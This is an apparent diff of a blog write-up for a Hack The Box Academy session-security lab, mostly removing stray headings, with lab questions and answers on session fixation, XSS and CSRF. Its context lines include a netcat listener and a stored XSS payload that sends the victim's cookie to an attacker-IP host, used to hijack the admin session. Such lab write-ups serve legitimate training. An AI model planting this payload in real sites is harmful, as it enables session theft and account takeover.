@@ -84,9 +84,6 @@ We can see our cookir value, under the parameter 'auth-session'.
 *_Figure 2.3 — Lab execution and output verification (Page 2)_*
 
 
-
-### window, to log in without the use of the credentials
-
 > **Lab Question (Page 3)**: If the HttpOnly flag was set, would the application still be vulnerable to session fixation? Answer Format: Yes or No
 >
 > **Flag / Answer**: `Yes`
@@ -109,7 +106,6 @@ from the application.
 
 ![Figure 3.1 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/session-security/p003_01.jpg)
 *_Figure 3.1 — Lab execution and output verification (Page 3)_*
-
 
 
 ### Cross-Site Scripting (XSS)
@@ -143,7 +139,6 @@ Answer: Yes
 Method:
 
 
-
 ### XSS & CSRF Chaining
 
 > **Lab Question (Page 5)**: Same Origin Policy cannot prevent an attacker from changing the visibility of @goldenpeacock467's profile. Answer Format: Yes or No
@@ -171,7 +166,6 @@ Answer: Yes
 Method:
 
 
-
 ### Capstone: Skills Assessment
 
 > **Lab Question (Page 6)**: Read the flag residing in the admin's public profile. Answer format: [string]
@@ -195,9 +189,6 @@ We use the provded credentials: 'heavycat106:rocknrol', and login:
 ![Figure 6.2 — Lab execution and output verification (Page 6)](/assets/images/posts/htb-academy/session-security/p006_02.jpg)
 *_Figure 6.2 — Lab execution and output verification (Page 6)_*
 
-
-
-### testing – we will alert 'hello'
 
 Checking the input fields, the 'Country' input field is susceptible to XSS, for
 testing – we will alert 'hello':
@@ -224,7 +215,6 @@ nc -lnvp 4444
 ```
 
 
-
 And on 'julie.rogers' profile on Country's field – we enter the payload:
 ```html
 <style>@keyframes x{}</style><video style="animation-name:x" onanimationend="window.location = 'http://<attacker-IP>:4444/index.php?c=' + document.cookie;"></video>
@@ -241,9 +231,6 @@ Now, we save – and enter the profile on incognito browser again:
 ![Figure 8.2 — Lab execution and output verification (Page 8)](/assets/images/posts/htb-academy/session-security/p008_02.png)
 *_Figure 8.2 — Lab execution and output verification (Page 8)_*
 
-
-
-### While on the browser we get seemingly empty country
 
 While on the browser we get seemingly empty country:
 
@@ -262,9 +249,6 @@ admin's auth-session.
 ![Figure 9.2 — Lab execution and output verification (Page 9)](/assets/images/posts/htb-academy/session-security/p009_02.jpg)
 *_Figure 9.2 — Lab execution and output verification (Page 9)_*
 
-
-
-### For we have the following endpoint
 
 For we have the following endpoint:
 `http://minilab.htb.net/submit-solution`
@@ -301,9 +285,6 @@ tools  →  Storage:
 *_Figure 10.3 — Lab execution and output verification (Page 10)_*
 
 
-
-### And refresh
-
 And refresh:
 
 We are now the admin.
@@ -318,9 +299,6 @@ Lets change his visibility to public, then access his profile with his listed em
 ![Figure 11.2 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/session-security/p011_02.jpg)
 *_Figure 11.2 — Lab execution and output verification (Page 11)_*
 
-
-
-### the admin user page
 
 > **Lab Question (Page 12)**: Go through the PCAP file residing in the admin's public profile and identify the flag. Answer format: FLAG{string}
 >
